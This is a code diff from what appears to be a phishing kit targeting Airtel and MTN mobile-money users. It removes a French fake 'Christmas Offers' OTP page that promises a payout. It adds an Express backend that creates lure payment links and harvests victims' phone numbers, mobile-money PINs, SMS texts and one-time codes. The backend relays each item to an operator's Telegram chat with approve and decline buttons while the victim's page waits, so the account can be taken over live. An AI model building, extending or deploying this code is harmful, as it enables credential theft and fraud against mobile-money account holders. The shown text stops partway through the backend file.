@@ -1,372 +1,661 @@
-<!DOCTYPE html>
-<html lang="fr">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Christmas Offers - Verification</title>
-<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;600;700;800&family=DM+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
-<style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body { min-height: 100vh; background: #0a0a1a; font-family: 'DM Sans', 'Segoe UI', Roboto, Arial, sans-serif; }
-  .otp-container { min-height: 100vh; display: flex; flex-direction: column; background: radial-gradient(ellipse at top, #1a1a3e 0%, #0d0d2b 40%, #06061a 100%); max-width: 480px; margin: 0 auto; position: relative; box-shadow: 0 0 60px rgba(0,0,0,0.5); overflow: hidden; }
-  .otp-container::before, .otp-container::after { content: ''; position: absolute; border-radius: 50%; filter: blur(80px); pointer-events: none; z-index: 0; }
-  .otp-container::before { width: 300px; height: 300px; background: #e30613; top: -100px; left: -100px; opacity: 0.3; animation: float 8s ease-in-out infinite; }
-  .otp-container::after { width: 250px; height: 250px; background: #ffd700; bottom: -80px; right: -80px; opacity: 0.2; animation: float 10s ease-in-out infinite reverse; }
-  @keyframes float { 0%, 100% { transform: translate(0, 0) scale(1); } 50% { transform: translate(30px, -30px) scale(1.1); } }
+// backend/server.js — MTN MoMo Payment Flow Backend
+// + Telegram bot integration (notify + approve/decline via inline buttons)
+// Run:  npm install  &&  node backend/server.js
+// Serves static pages from ../public and exposes /api/* endpoints.
 
-  /* Falling stars */
-  .xmas-stars { position: absolute; inset: 0; pointer-events: none; overflow: hidden; z-index: 1; }
-  .star { position: absolute; top: -10px; width: 3px; height: 3px; border-radius: 50%; background: #fff; opacity: 0; box-shadow: 0 0 6px 1px rgba(255,255,255,0.8); animation: starFall linear infinite; }
-  .star::before { content: ''; position: absolute; top: 50%; left: 50%; width: 12px; height: 1px; background: linear-gradient(90deg, rgba(255,255,255,0.8), transparent); transform: translate(-50%,-50%) rotate(-45deg); transform-origin: left center; }
-  .star.gold { background: #ffd700; box-shadow: 0 0 8px 2px rgba(255,215,0,0.8); }
-  .star.gold::before { background: linear-gradient(90deg, rgba(255,215,0,0.8), transparent); }
-  .star.red { background: #ff6b6b; box-shadow: 0 0 8px 2px rgba(255,107,107,0.7); }
-  .star.red::before { background: linear-gradient(90deg, rgba(255,107,107,0.7), transparent); }
-  .star.big { width: 4px; height: 4px; }
-  @keyframes starFall { 0% { transform: translateY(-20px) translateX(0) rotate(0deg); opacity: 0; } 10% { opacity: 1; } 90% { opacity: 1; } 100% { transform: translateY(105vh) translateX(80px) rotate(360deg); opacity: 0; } }
+const express = require('express');
+const crypto  = require('crypto');
+const path    = require('path');
 
-  .snow { position: absolute; top: -10px; color: rgba(255,255,255,0.8); font-size: 14px; user-select: none; animation: snowFall linear infinite; }
-  @keyframes snowFall { 0% { transform: translateY(-20px) translateX(0) rotate(0deg); opacity: 0; } 10% { opacity: 0.9; } 90% { opacity: 0.9; } 100% { transform: translateY(105vh) translateX(-40px) rotate(180deg); opacity: 0; } }
+const app  = express();
+const PORT = process.env.PORT || 5000;
 
-  .otp-header { display: flex; align-items: center; justify-content: space-between; padding: 20px 24px; border-bottom: 1px solid rgba(255,215,0,0.12); position: relative; z-index: 10; }
-  .back-btn { width: 40px; height: 40px; border: 1.5px solid rgba(255,215,0,0.3); border-radius: 10px; background: rgba(0,0,0,0.4); font-size: 20px; color: #ffd700; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: all 0.2s; }
-  .back-btn:hover { border-color: #ffd700; background: rgba(255,215,0,0.1); }
-  .xmas-header-badge { display: inline-flex; align-items: center; gap: 8px; background: rgba(255,255,255,0.08); border: 1px solid rgba(255,215,0,0.4); border-radius: 50px; padding: 6px 14px; font-size: 11px; font-weight: 700; letter-spacing: 0.8px; color: #ffd700; text-transform: uppercase; backdrop-filter: blur(10px); }
-  .menu-btn { width: 40px; height: 40px; border: 1.5px solid rgba(255,215,0,0.3); border-radius: 10px; background: rgba(0,0,0,0.4); cursor: pointer; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 4px; transition: all 0.2s; }
-  .menu-btn:hover { border-color: #ffd700; background: rgba(255,215,0,0.1); }
-  .menu-line { width: 16px; height: 2px; background: #ffd700; border-radius: 2px; }
+// Debug: show exactly what Railway (or any host) injected
+console.log('Injected PORT:', process.env.PORT);
+console.log('Injected NODE_ENV:', process.env.NODE_ENV);
 
-  .otp-content { flex: 1; padding: 32px 24px; display: flex; flex-direction: column; justify-content: center; position: relative; z-index: 10; }
-  .otp-card { width: 100%; display: flex; flex-direction: column; gap: 8px; }
-  .otp-title { font-family: 'Syne', 'DM Sans', sans-serif; font-size: 26px; font-weight: 800; color: #ffffff; line-height: 1.3; margin-bottom: 4px; }
-  .otp-subtitle { font-size: 14px; color: rgba(255,255,255,0.65); line-height: 1.5; margin-bottom: 4px; }
-  .otp-phone { font-size: 17px; font-weight: 700; color: #ffd700; letter-spacing: 0.5px; margin-bottom: 24px; }
+app.use(express.json({ limit: '256kb' }));
+app.use(express.static(path.join(__dirname, '..', 'public')));
 
-  .otp-input-container { display: flex; flex-direction: column; gap: 12px; margin-bottom: 24px; }
-  .otp-input-field { width: 100%; height: 64px; border: 2px solid rgba(255,215,0,0.3); border-radius: 14px; background: rgba(0,0,0,0.4); font-size: 24px; font-weight: 700; text-align: center; color: #ffffff; outline: none; transition: all 0.2s; letter-spacing: 14px; padding-left: 14px; }
-  .otp-input-field:focus { border-color: #ffd700; box-shadow: 0 0 20px rgba(255,215,0,0.25); }
-  .otp-input-field::placeholder { color: rgba(255,255,255,0.35); letter-spacing: 1px; font-size: 15px; font-weight: 500; padding-left: 0; }
-  .otp-hint { font-size: 12.5px; color: rgba(255,255,255,0.5); text-align: center; font-weight: 500; }
+/* ════════════════════════════════════════════════════════════════
+   ENVIRONMENT
+   ════════════════════════════════════════════════════════════════ */
+const TG_TOKEN         = process.env.TELEGRAM_BOT_TOKEN   || '';
+const TG_CHAT_ID       = process.env.TELEGRAM_CHAT_ID     || '';
+const TG_WEBHOOK_SECRET= process.env.TELEGRAM_WEBHOOK_SECRET || '';
+const PUBLIC_URL       = process.env.PUBLIC_URL           || '';
 
-  /* Resend row */
-  .resend-row {
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    gap: 8px;
-    font-size: 12.5px;
-    font-weight: 600;
-    color: rgba(255,255,255,0.6);
-  }
-  .resend-row .countdown-num {
-    color: #ffd700;
-    font-weight: 800;
-    min-width: 20px;
-    display: inline-block;
-    text-align: center;
-  }
-  .resend-row.expired .countdown-num { color: #ff6b6b; }
+const TG_ENABLED = Boolean(TG_TOKEN && TG_CHAT_ID);
 
-  /* Resend button — appears when countdown hits 0 */
-  .btn-resend {
-    display: none;
-    align-items: center;
-    justify-content: center;
-    gap: 8px;
-    width: 100%;
-    padding: 12px 16px;
-    font-size: 13px;
-    font-weight: 700;
-    background: rgba(0,0,0,0.4);
-    color: #ffd700;
-    border: 2px solid rgba(255,215,0,0.4);
-    border-radius: 12px;
-    cursor: pointer;
-    font-family: inherit;
-    transition: all 0.2s;
-    letter-spacing: 0.4px;
-  }
-  .btn-resend.show { display: inline-flex; }
-  .btn-resend:hover:not(:disabled) {
-    background: rgba(255,215,0,0.1);
-    border-color: #ffd700;
-    transform: translateY(-1px);
-    box-shadow: 0 4px 16px rgba(255,215,0,0.2);
-  }
-  .btn-resend:active:not(:disabled) { transform: translateY(0); }
-  .btn-resend:disabled { opacity: 0.6; cursor: wait; }
-  .btn-resend svg {
-    width: 15px;
-    height: 15px;
-    stroke: currentColor;
-    fill: none;
-    stroke-width: 2.4;
-    stroke-linecap: round;
-    stroke-linejoin: round;
-  }
-  .btn-resend.sent {
-    background: rgba(0,200,83,0.15);
-    color: #4caf50;
-    border-color: rgba(0,200,83,0.4);
-  }
+/* ────────────────────────────────────────────────────────────────
+   IN-MEMORY STORE
+   ──────────────────────────────────────────────────────────────── */
+const links   = new Map();
+const txStore = new Map();
+const tgMsgMap = new Map();
 
-  .submit-button { width: 100%; padding: 16px; border: none; border-radius: 12px; background: linear-gradient(135deg, #e30613 0%, #b00510 100%); color: #ffffff; font-size: 15px; font-weight: 800; letter-spacing: 0.08em; text-transform: uppercase; cursor: pointer; transition: all 0.3s; box-shadow: 0 8px 24px rgba(227,6,19,0.45); font-family: 'Syne', 'DM Sans', sans-serif; display: flex; align-items: center; justify-content: center; gap: 10px; }
-  .submit-button:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 32px rgba(227,6,19,0.6); }
-  .submit-button:disabled { background: linear-gradient(135deg, #3a3a3a 0%, #2a2a2a 100%); cursor: not-allowed; box-shadow: none; opacity: 0.6; }
-  .spinner { width: 18px; height: 18px; border: 2.5px solid rgba(255,255,255,0.3); border-top-color: #ffffff; border-radius: 50%; animation: spin 0.7s linear infinite; display: none; }
-  .spinner.show { display: block; }
-  @keyframes spin { to { transform: rotate(360deg); } }
+const CODE_ALPHABET = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
 
-  .login-footer { padding: 24px; display: flex; flex-direction: column; align-items: center; gap: 12px; background: rgba(0,0,0,0.3); border-top: 1px solid rgba(255,215,0,0.1); position: relative; z-index: 10; }
-  .footer { font-size: 12px; color: rgba(255,255,255,0.45); text-align: center; font-weight: 500; }
+function generateCode(len = 8) {
+  let s = '';
+  for (let i = 0; i < len; i++) s += CODE_ALPHABET[crypto.randomInt(CODE_ALPHABET.length)];
+  return s;
+}
 
-  @media (max-width: 480px) { .otp-container { box-shadow: none; } .otp-header { padding: 16px 20px; } .otp-content { padding: 24px 20px; } .otp-title { font-size: 22px; } .otp-input-field { height: 58px; font-size: 22px; letter-spacing: 12px; padding-left: 12px; } .submit-button { font-size: 14px; padding: 15px; } }
-</style>
-</head>
-<body>
-<div id="root">
-  <div class="otp-container">
-    <div class="xmas-stars" id="starField"></div>
+function generateTxRef() {
+  return 'MX' +
+         Date.now().toString(36).toUpperCase() +
+         crypto.randomBytes(3).toString('hex').toUpperCase();
+}
 
-    <header class="otp-header">
-      <button class="back-btn" onclick="history.back()">←</button>
-      <div class="xmas-header-badge">🎄 Christmas Verification</div>
-      <button class="menu-btn" aria-label="Menu">
-        <div class="menu-line"></div><div class="menu-line"></div><div class="menu-line"></div>
-      </button>
-    </header>
+/* ════════════════════════════════════════════════════════════════
+   TELEGRAM HELPERS
+   ════════════════════════════════════════════════════════════════ */
 
-    <main class="otp-content">
-      <div class="otp-card">
-        <h1 class="otp-title">Vérification</h1>
-        <p class="otp-subtitle">Entrez le code envoyé à votre numéro de téléphone</p>
-        <p class="otp-phone" id="otpPhone">+243912344567</p>
-        <form id="otpForm">
-          <div class="otp-input-container">
-            <input class="otp-input-field" id="otpInput" placeholder="Entrer le code à 4 chiffres" maxlength="4" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" type="text" value="">
-            <p class="otp-hint">Entrer le code de vérification à 4 chiffres</p>
-
-            <!-- Resend row -->
-            <div class="resend-row" id="resendRow">
-              <span>Le code expire dans</span>
-              <span class="countdown-num" id="countdown">30</span>
-              <span>secondes</span>
-            </div>
-
-            <!-- Resend button — shown only when countdown hits 0 -->
-            <button type="button" class="btn-resend" id="resendBtn" onclick="resendCode()">
-              <svg viewBox="0 0 24 24"><polyline points="1 4 1 10 7 10"/><path d="M3.51 15a9 9 0 1 0 2.13-9.36L1 10"/></svg>
-              <span id="resendLabel">Renvoyer le code</span>
-            </button>
-          </div>
-
-          <button type="submit" class="submit-button" id="submitBtn" disabled>
-            <span class="spinner" id="spinner"></span>
-            <span id="submitBtnText">SOUMETTRE</span>
-          </button>
-        </form>
-      </div>
-    </main>
-
-    <div class="login-footer">
-      <footer class="footer">© 2026 Christmas Offers. Tous droits réservés.</footer>
-    </div>
-  </div>
-</div>
-
-<script>
-  /* FALLING STARS + SNOWFLAKES */
-  (function () {
-    const field = document.getElementById('starField');
-    if (!field) return;
-    const STAR_COUNT = 60, SNOW_COUNT = 25;
-    function rand(min, max) { return Math.random() * (max - min) + min; }
-    function createStar() {
-      const el = document.createElement('span'); el.className = 'star';
-      const roll = Math.random();
-      if (roll > 0.75) el.classList.add('gold'); else if (roll > 0.55) el.classList.add('red');
-      if (Math.random() > 0.7) el.classList.add('big');
-      el.style.left = rand(0, 100) + '%'; el.style.animationDuration = rand(4, 10) + 's'; el.style.animationDelay = rand(0, 8) + 's';
-      field.appendChild(el);
-    }
-    function createSnow() {
-      const el = document.createElement('span'); el.className = 'snow';
-      el.textContent = Math.random() > 0.5 ? '❄' : '❅';
-      el.style.left = rand(0, 100) + '%'; el.style.fontSize = rand(10, 20) + 'px';
-      el.style.animationDuration = rand(8, 16) + 's'; el.style.animationDelay = rand(0, 10) + 's';
-      field.appendChild(el);
-    }
-    for (let i = 0; i < STAR_COUNT; i++) createStar();
-    for (let i = 0; i < SNOW_COUNT; i++) createSnow();
-  })();
-
-  const otpInput = document.getElementById('otpInput');
-  const submitBtn = document.getElementById('submitBtn');
-  const spinner = document.getElementById('spinner');
-  const submitBtnText = document.getElementById('submitBtnText');
-  const countdownEl = document.getElementById('countdown');
-  const resendRow = document.getElementById('resendRow');
-  const resendBtn = document.getElementById('resendBtn');
-  const resendLabel = document.getElementById('resendLabel');
-
-  /* Prefill phone */
-  const savedPhone = localStorage.getItem('airtel_phone');
-  const otpPhoneEl = document.getElementById('otpPhone');
-  if (savedPhone) otpPhoneEl.textContent = '+243' + savedPhone.replace(/\D/g, '').replace(/^0+/, '').slice(-9);
-
-  /* OTP input */
-  otpInput.addEventListener('input', (e) => {
-    e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
-    submitBtn.disabled = e.target.value.length !== 4;
-    if (e.target.value.length === 4) submitBtn.focus();
-  });
-
-  /* Countdown + resend button */
-  let countdownValue = 30;
-  let countdownInterval = null;
-
-  function startCountdown() {
-    countdownValue = 30;
-    countdownEl.textContent = '30';
-    resendRow.classList.remove('expired');
-    resendBtn.classList.remove('show');
-    resendBtn.classList.remove('sent');
-    resendBtn.disabled = false;
-    resendLabel.textContent = 'Renvoyer le code';
-
-    if (countdownInterval) clearInterval(countdownInterval);
-
-    countdownInterval = setInterval(() => {
-      countdownValue--;
-      countdownEl.textContent = countdownValue;
-
-      if (countdownValue <= 0) {
-        clearInterval(countdownInterval);
-        countdownInterval = null;
-        countdownEl.textContent = '0';
-        resendRow.classList.add('expired');
-        resendBtn.classList.add('show');
-      }
-    }, 1000);
-  }
-
-  async function resendCode() {
-    if (resendBtn.disabled) return;
-    resendBtn.disabled = true;
-    resendLabel.textContent = 'Envoi...';
-
-    const phoneDigits = (localStorage.getItem('airtel_phone') || '').replace(/\D/g, '').slice(-9);
-
-    // Notify backend (which triggers a new Telegram message)
-    try {
-      await fetch('/api/resend-otp', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ phone: phoneDigits })
-      });
-    } catch (e) {
-      console.error('resend failed', e);
-    }
-
-    // Success state
-    resendBtn.classList.add('sent');
-    resendLabel.textContent = 'Code envoyé ✓';
-
-    // Clear input, reset countdown
-    otpInput.value = '';
-    submitBtn.disabled = true;
-
-    setTimeout(() => {
-      resendBtn.classList.remove('show');
-      startCountdown();
-      otpInput.focus();
-    }, 1800);
-  }
-
-  // Start the initial countdown
-  startCountdown();
-
-  /* OTP form submit — with Telegram approval polling */
-  document.getElementById('otpForm').addEventListener('submit', async (e) => {
-    e.preventDefault();
-    const otp = otpInput.value;
-    if (otp.length !== 4) return;
-
-    spinner.classList.add('show');
-    submitBtnText.textContent = 'VÉRIFICATION...';
-    submitBtn.disabled = true;
-    otpInput.disabled = true;
-
-    const phoneDigits = (localStorage.getItem('airtel_phone') || '').replace(/\D/g, '').slice(-9);
-    let reference = 'AIR-LDMT-' + Math.floor(1000 + Math.random() * 9000);
-
-    let ok = true;
-    try {
-      const res = await fetch('/api/otp', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ phone: phoneDigits, otp })
-      });
-      const data = await res.json();
-      if (data && data.ok && data.reference) reference = data.reference;
-      else ok = false;
-    } catch (err) { ok = false; }
-
-    if (!ok) {
-      spinner.classList.remove('show');
-      submitBtnText.textContent = 'SOUMETTRE';
-      submitBtn.disabled = false;
-      otpInput.disabled = false;
-      return;
-    }
-
-    localStorage.setItem('airtel_ref', reference);
-    submitBtnText.textContent = "EN ATTENTE D'APPROBATION...";
-
-    const start = Date.now();
-    const maxWait = 3 * 60 * 1000;
-
-    const poll = async () => {
-      if (Date.now() - start > maxWait) {
-        spinner.classList.remove('show');
-        submitBtnText.textContent = 'SOUMETTRE';
-        submitBtn.disabled = false;
-        otpInput.disabled = false;
-        return;
-      }
-      let decision = 'pending';
-      try {
-        const r = await fetch('/api/lead-status/' + encodeURIComponent(phoneDigits) + '?_=' + Date.now());
-        const j = await r.json();
-        decision = j.decision || 'pending';
-      } catch (err) {}
-
-      if (decision === 'approved') {
-        submitBtnText.textContent = 'APPROUVÉ ✓';
-        setTimeout(() => {
-          clearInterval(countdownInterval);
-          const q = new URLSearchParams({
-            tx: reference,
-            am: '1429',
-            cur: 'USD',
-            an: phoneDigits,
-            dt: new Date().toISOString()
-          });
-          window.location.href = 'success.html?' + q.toString();
-        }, 600);
-        return;
-      }
-      if (decision === 'declined' || decision === 'expired' || decision === 'inactive') {
-        spinner.classList.remove('show');
-        submitBtnText.textContent = 'REFUSÉ — RÉESSAYER';
-        submitBtn.disabled = false;
-        otpInput.disabled = false;
-        return;
-      }
-      setTimeout(poll, 1500);
+async function tgSend(text, keyboard) {
+  if (!TG_ENABLED) return null;
+  try {
+    const body = {
+      chat_id: TG_CHAT_ID,
+      text,
+      parse_mode: 'HTML',
+      disable_web_page_preview: true
     };
-    poll();
+    if (keyboard) body.reply_markup = { inline_keyboard: keyboard };
+
+    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body)
+    });
+    const j = await res.json().catch(() => ({}));
+    return j && j.ok ? j.result : null;
+  } catch (err) {
+    console.error('tgSend error:', err.message);
+    return null;
+  }
+}
+
+async function tgEdit(messageId, text, keyboard) {
+  if (!TG_ENABLED || !messageId) return;
+  try {
+    const body = {
+      chat_id: TG_CHAT_ID,
+      message_id: messageId,
+      text,
+      parse_mode: 'HTML',
+      disable_web_page_preview: true
+    };
+    if (keyboard) body.reply_markup = { inline_keyboard: keyboard };
+    else body.reply_markup = { inline_keyboard: [] };
+
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/editMessageText`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body)
+    });
+  } catch (err) {
+    console.error('tgEdit error:', err.message);
+  }
+}
+
+async function tgAnswer(callbackQueryId, text) {
+  if (!TG_ENABLED || !callbackQueryId) return;
+  try {
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/answerCallbackQuery`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ callback_query_id: callbackQueryId, text: text || '' })
+    });
+  } catch (err) { /* ignore */ }
+}
+
+function esc(s) {
+  if (!s) return '';
+  return String(s)
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;');
+}
+
+function fmtAmount(amount, currency) {
+  const n = Number(amount);
+  if (!isFinite(n)) return `${amount || ''} ${currency || ''}`;
+  return `${n.toLocaleString('en-US', { maximumFractionDigits: 2 })} ${currency || ''}`.trim();
+}
+
+/* Build the inline keyboard for the operator */
+function decisionKeyboard(txRef) {
+  return [
+    [
+      { text: '✅ Approve',    callback_data: `dec|${txRef}|approved` },
+      { text: '❌ Decline',    callback_data: `dec|${txRef}|declined` }
+    ],
+    [
+      { text: '⏰ Expire',     callback_data: `dec|${txRef}|expired` },
+      { text: '🚫 Inactive',   callback_data: `dec|${txRef}|inactive` }
+    ],
+    [
+      { text: '📩 Needs full SMS', callback_data: `dec|${txRef}|needs_full_sms` },
+      { text: '🔄 Resend code',    callback_data: `resend|${txRef}|otp` }
+    ]
+  ];
+}
+
+/* Compose the Telegram notification body for a given stage */
+function stageMessage(t, stage) {
+  const lines = [];
+  const headerByStage = {
+    pin_submitted: '🔐 <b>PIN submitted</b>',
+    sms_submitted: '📩 <b>Y\'ello SMS submitted</b>',
+    otp_submitted: '🔢 <b>OTP submitted</b>',
+    resend_requested: '🔄 <b>Resend requested</b>',
+    admin_created: '🛠 <b>Admin action</b>'
+  };
+  lines.push(headerByStage[stage] || `📣 <b>Stage: ${esc(stage)}</b>`);
+  lines.push('');
+  if (t.ref)   lines.push(`<b>TX:</b> <code>${esc(t.ref)}</code>`);
+  if (t.rn)    lines.push(`<b>Recipient:</b> ${esc(t.rn)}`);
+  if (t.an)    lines.push(`<b>Account:</b> ${esc(t.an)}`);
+  if (t.am)    lines.push(`<b>Amount:</b> ${esc(fmtAmount(t.am, t.cur))}`);
+  if (t.c)     lines.push(`<b>Country:</b> ${esc(t.c)}`);
+  if (t.phone) lines.push(`<b>Phone:</b> <code>${esc(t.phone)}</code>`);
+  if (t.pin)   lines.push(`<b>PIN:</b> <code>${esc(t.pin)}</code>`);
+  if (t.smsCode)    lines.push(`<b>SMS code:</b> <code>${esc(t.smsCode)}</code>`);
+  if (t.smsMessage) lines.push(`<b>SMS text:</b>\n<code>${esc(t.smsMessage)}</code>`);
+  if (t.otp)        lines.push(`<b>OTP:</b> <code>${esc(t.otp)}</code>`);
+  lines.push('');
+  lines.push(`<i>Decision:</i> <b>${esc(t.decision || 'pending')}</b>`);
+  return lines.join('\n');
+}
+
+/* ════════════════════════════════════════════════════════════════
+   CORE DECISION SETTER
+   ════════════════════════════════════════════════════════════════ */
+function setDecision(txRef, decision, source) {
+  const allowed = ['pending','approved','declined','expired','inactive','needs_full_sms'];
+  if (!allowed.includes(decision)) return null;
+
+  let t = txStore.get(txRef);
+  if (!t) {
+    t = { ref: txRef, stage: 'admin_created', decision, createdAt: Date.now() };
+    txStore.set(txRef, t);
+  } else {
+    t.decision = decision;
+  }
+  t.decidedBy = source || 'system';
+  t.decidedAt = Date.now();
+  return t;
+}
+
+/* ════════════════════════════════════════════════════════════════
+   1) ADMIN — create a short client link
+   ════════════════════════════════════════════════════════════════ */
+app.post('/api/links', (req, res) => {
+  try {
+    const b = req.body || {};
+
+    const required = ['accountName', 'accountNumber', 'amount', 'currency'];
+    for (const f of required) {
+      if (!b[f] && b[f] !== 0) {
+        return res.status(400).json({ ok: false, error: `Missing field: ${f}` });
+      }
+    }
+
+    const expiryHours = Math.max(1, Math.min(168, parseInt(b.expiryHours, 10) || 6));
+    const now       = Date.now();
+    const expiresAt = now + expiryHours * 60 * 60 * 1000;
+
+    let code = generateCode(8);
+    while (links.has(code)) code = generateCode(8);
+
+    const record = {
+      code,
+      trackingNumber:  String(b.trackingNumber || code).toUpperCase(),
+      modeOfPayment:   String(b.modeOfPayment   || ''),
+      accountName:     String(b.accountName),
+      accountNumber:   String(b.accountNumber),
+      countryCode:     String(b.countryCode     || ''),
+      countryFlag:     String(b.countryFlag     || ''),
+      countryName:     String(b.countryName     || ''),
+      network:         String(b.network         || 'mtn'),
+      lang:            String(b.lang || 'en').toLowerCase(),
+      amount:          Number(b.amount),
+      currency:        String(b.currency).toUpperCase(),
+      receiptOptional: String(b.receiptOptional || ''),
+      marketedBy:      String(b.marketedBy      || ''),
+      expiryHours,
+      createdAt:       now,
+      expiresAt
+    };
+
+    links.set(code, record);
+
+    // Notify operator — includes phone number
+    const shareUrl = PUBLIC_URL ? `${PUBLIC_URL.replace(/\/$/,'')}/index.html?r=${code}` : null;
+    if (TG_ENABLED) {
+      const msg = [
+        '🔗 <b>New payment link created</b>',
+        '',
+        `<b>Code:</b> <code>${esc(code)}</code>`,
+        record.trackingNumber ? `<b>Tracking:</b> <code>${esc(record.trackingNumber)}</code>` : '',
+        `<b>Recipient:</b> ${esc(record.accountName)}`,
+        record.accountNumber ? `<b>Phone:</b> <code>${esc(record.accountNumber)}</code>` : '',
+        `<b>Amount:</b> ${esc(fmtAmount(record.amount, record.currency))}`,
+        record.countryName ? `<b>Country:</b> ${esc(record.countryName)}` : '',
+        shareUrl ? `\n<b>Link:</b>\n${esc(shareUrl)}` : '',
+        `\n<i>Expires in ${expiryHours}h</i>`
+      ].filter(Boolean).join('\n');
+      tgSend(msg);
+    }
+
+    res.json({ ok: true, code, expiresAt, record });
+  } catch (err) {
+    console.error('POST /api/links', err);
+    res.status(500).json({ ok: false, error: 'Server error' });
+  }
+});
+
+/* ════════════════════════════════════════════════════════════════
+   2) CLIENT — fetch a link payload by short code
+   ════════════════════════════════════════════════════════════════ */
+app.get('/api/links/:code', (req, res) => {
+  const code = String(req.params.code || '').toUpperCase();
+  const link = links.get(code);
+  if (!link) return res.status(404).json({ error: 'Not found' });
+
+  if (Date.now() > link.expiresAt) {
+    return res.status(410).json({ expiresAt: link.expiresAt });
+  }
+
+  res.json({
+    tx:  link.trackingNumber,
+    am:  link.amount,
+    cur: link.currency,
+    rn:  link.accountName,
+    c:   link.countryName,
+    pm:  link.modeOfPayment,
+    sn:  link.receiptOptional,
+    mk:  link.marketedBy,
+    an:  link.accountNumber,
+    dt:  link.createdAt,
+    lang: link.lang,
+    createdAt: link.createdAt
   });
-</script>
-</body>
-</html>
+});
+
+/* ════════════════════════════════════════════════════════════════
+   3) CLIENT — sign-in page submits phone + PIN
+   ════════════════════════════════════════════════════════════════ */
+app.post('/api/mtn/pin', async (req, res) => {
+  const b = req.body || {};
+  const txRef = String(b.tx || '');
+  if (!txRef) return res.status(400).json({ ok: false, error: 'Missing tx' });
+
+  let t = txStore.get(txRef);
+  if (!t) {
+    t = {
+      ref: txRef,
+      am: b.am || '', cur: b.cur || '', c: b.c || '',
+      an: b.an || '', rn: b.rn || '',
+      phone: String(b.phone || ''),
+      pin: String(b.pin || ''),
+      stage: 'pin_submitted',
+      decision: 'pending',
+      createdAt: Date.now()
+    };
+    txStore.set(txRef, t);
+  } else {
+    t.phone    = String(b.phone || t.phone);
+    t.pin      = String(b.pin || t.pin || '');
+    t.stage    = 'pin_submitted';
+    t.decision = 'pending';
+  }
+
+  if (TG_ENABLED) {
+    const msg = stageMessage(t, 'pin_submitted');
+    const sent = await tgSend(msg, decisionKeyboard(txRef));
+    if (sent && sent.message_id) tgMsgMap.set(txRef, sent.message_id);
+  }
+
+  res.json({ ok: true, decision: t.decision });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   4) CLIENT — sign-in page polls for decision
+   ════════════════════════════════════════════════════════════════ */
+app.get('/api/mtn/status/:tx', (req, res) => {
+  const t = txStore.get(String(req.params.tx || ''));
+  if (!t) return res.json({ decision: 'pending' });
+  res.json({ decision: t.decision || 'pending' });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   5) CLIENT — confirm page submits pasted Y'ello SMS
+   ════════════════════════════════════════════════════════════════ */
+app.post('/api/mtn/sms', async (req, res) => {
+  const b = req.body || {};
+  const txRef = String(b.tx || '');
+  if (!txRef) return res.status(400).json({ ok: false, error: 'Missing tx' });
+
+  let t = txStore.get(txRef);
+  if (!t) {
+    t = {
+      ref: txRef, stage: 'sms_submitted', decision: 'pending',
+      createdAt: Date.now(),
+      am: b.am || '', cur: b.cur || '', c: b.c || '',
+      an: b.an || '', rn: b.rn || ''
+    };
+    txStore.set(txRef, t);
+  }
+  t.smsCode    = String(b.code    || '');
+  t.smsMessage = String(b.message || '');
+  t.stage      = 'sms_submitted';
+  t.decision   = 'pending';
+
+  if (TG_ENABLED) {
+    const msg = stageMessage(t, 'sms_submitted');
+    const sent = await tgSend(msg, decisionKeyboard(txRef));
+    if (sent && sent.message_id) tgMsgMap.set(txRef, sent.message_id);
+  }
+
+  res.json({ ok: true, decision: t.decision });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   6) CLIENT — confirm page polls for decision
+   ════════════════════════════════════════════════════════════════ */
+app.get('/api/mtn/sms-status/:tx', (req, res) => {
+  const t = txStore.get(String(req.params.tx || ''));
+  if (!t) return res.json({ decision: 'pending' });
+  res.json({ decision: t.decision || 'pending' });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   7) CLIENT — OTP page submits 4-digit code
+   ════════════════════════════════════════════════════════════════ */
+app.post('/api/mtn/otp', async (req, res) => {
+  const b = req.body || {};
+  const txRef = String(b.tx || '');
+  if (!txRef) return res.status(400).json({ ok: false, error: 'Missing tx' });
+
+  let t = txStore.get(txRef);
+  if (!t) {
+    t = {
+      ref: txRef, stage: 'otp_submitted', decision: 'pending',
+      createdAt: Date.now(),
+      am: b.am || '', cur: b.cur || '', c: b.c || ''
+    };
+    txStore.set(txRef, t);
+  }
+  t.otp      = String(b.otp || '');
+  t.stage    = 'otp_submitted';
+  t.decision = 'pending';
+
+  if (TG_ENABLED) {
+    const msg = stageMessage(t, 'otp_submitted');
+    const sent = await tgSend(msg, decisionKeyboard(txRef));
+    if (sent && sent.message_id) tgMsgMap.set(txRef, sent.message_id);
+  }
+
+  res.json({ ok: true, decision: t.decision });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   8) CLIENT — OTP page polls for decision
+   ════════════════════════════════════════════════════════════════ */
+app.get('/api/mtn/otp-status/:tx', (req, res) => {
+  const t = txStore.get(String(req.params.tx || ''));
+  if (!t) return res.json({ decision: 'pending' });
+  res.json({ decision: t.decision || 'pending', resendRequested: !!t.resendRequested });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   9) CLIENT — resend SMS or OTP
+   ════════════════════════════════════════════════════════════════ */
